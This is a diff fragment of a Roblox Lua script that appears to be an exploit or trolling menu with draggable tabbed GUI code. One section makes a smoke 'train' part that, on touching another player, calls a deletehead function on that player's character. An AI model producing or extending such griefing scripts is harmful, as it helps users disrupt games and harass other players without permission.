+				if v:IsA("BasePart") or v:IsA("MeshPart") then
+					spawn(function()
+						v.Anchored = false
+					end)
+				end
+			end
+	
+	
+			spawn(function()
+				synctrans(smoke, 1)
+			end)
+			spawn(function()
+				setweld(smoke, torso, smoke)
+			end)
+			spawn(function() 
+				addSmoke(smoke, Color3.fromRGB(30, 30, 30), 5)
+			end)
+			spawn(function()
+				setanchor(smoke,false)
+			end)
+			spawn(function()
+				setcollision(smoke, false) smoke.CanCollide = false
+			end)
+			function sound(id) s = Instance.new("Sound",workspace); s.SoundId = "rbxassetid://"..id; s.Volume = 1 end
+	
+	
+			xd()
+	
+	
+	
+			debounce = {}
+	
+	
+			trainpart.Touched:Connect(function(p)
+	
+	
+	
+				local model = p:FindFirstAncestorOfClass("Model")
+	
+	
+	
+				if not model then
+	
+	
+					return
+	
+	
+				end
+	
+	
+	
+				local hum = model:FindFirstChildOfClass("Humanoid")
+	
+	
+	
+				if not hum then
+	
+	
+					return
+	
+	
+				end
+	
+	
+	
+				local players = game.Players:GetPlayerFromCharacter(model)
+	
+	
+	
+				if not players then
+	
+	
+					return
+	
+	
+				end
+	
+	
+				if players == player then
+	
+	
+					return
+	
+	
+				end
+	
+	
+	
+	
+	
+	
+				if model:FindFirstChild("Head") then
+	
+	
+					deletehead(model.Head)
+	
+	
+				end
+	
+	
+	
+				sound(475073913)
+	
+	
+				s:Play()
+	
+	
+	
+			end)
+	
+	
+		end)
+	end)
+end;
+task.spawn(C_6d);
+-- StarterGui.ScreenGui.Frame.LocalScript
+local function C_6e()
+local script = G2L["6e"];
+	local UserInputService = game:GetService("UserInputService")
+	local frame = script.Parent
+	local gui = frame.Parent -- The ScreenGui
+	
+	-- Define your UI elements here based on the image you provided
+	local home = frame:WaitForChild("home")
+	local main = frame:WaitForChild("main")
+	local localplayer = frame:WaitForChild("localplayer")
+	
+	-- Define your buttons here
+	local homeButton = frame:WaitForChild("homebutton")
+	local mainButton = frame:WaitForChild("mainbutton")
+	local localplayerButton = frame:WaitForChild("localplayerbutton")
+	
+	-- ==========================================
+	-- 1. DRAGGING LOGIC
+	-- ==========================================
+	local dragging
+	local dragInput
+	local dragStart
+	local startPos
+	
+	local function update(input)
+		local delta = input.Position - dragStart
+		frame.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + delta.X, startPos.Y.Scale, startPos.Y.Offset + delta.Y)
+	end
+	
+	frame.InputBegan:Connect(function(input)
+		if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+			dragging = true
+			dragStart = input.Position
+			startPos = frame.Position
+	
+			input.Changed:Connect(function()
+				if input.UserInputState == Enum.UserInputState.End then
+					dragging = false
+				end
+			end)
+		end
+	end)
+	
+	frame.InputChanged:Connect(function(input)
+		if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
+			dragInput = input
+		end
+	end)
+	
+	UserInputService.InputChanged:Connect(function(input)
+		if input == dragInput and dragging then
+			update(input)
+		end
+	end)
+	
+	-- ==========================================
+	-- 2. BUTTON SWITCHING LOGIC
+	-- ==========================================
+	
+	-- Function to hide all menus
+	local function hideAll()
+		home.Visible = false
+		main.Visible = false
+		localplayer.Visible = false
+	end
+	
+	-- Home Button Clicked
+	homeButton.MouseButton1Click:Connect(function()
+		hideAll()
+		home.Visible = true
+	end)
+	
+	-- Main Button Clicked
+	mainButton.MouseButton1Click:Connect(function()
+		hideAll()
+		main.Visible = true
+	end)
+	
+	-- Local Player Button Clicked
+	localplayerButton.MouseButton1Click:Connect(function()
+		hideAll()
+		localplayer.Visible = true
+	end)
+	
+	-- Optional: Set a default tab to be open when the game starts
+	-- (e.g., show the main menu first)
+	hideAll()
+	home.Visible = true 
+end;
+task.spawn(C_6e);
+
+return G2L["1"], require;
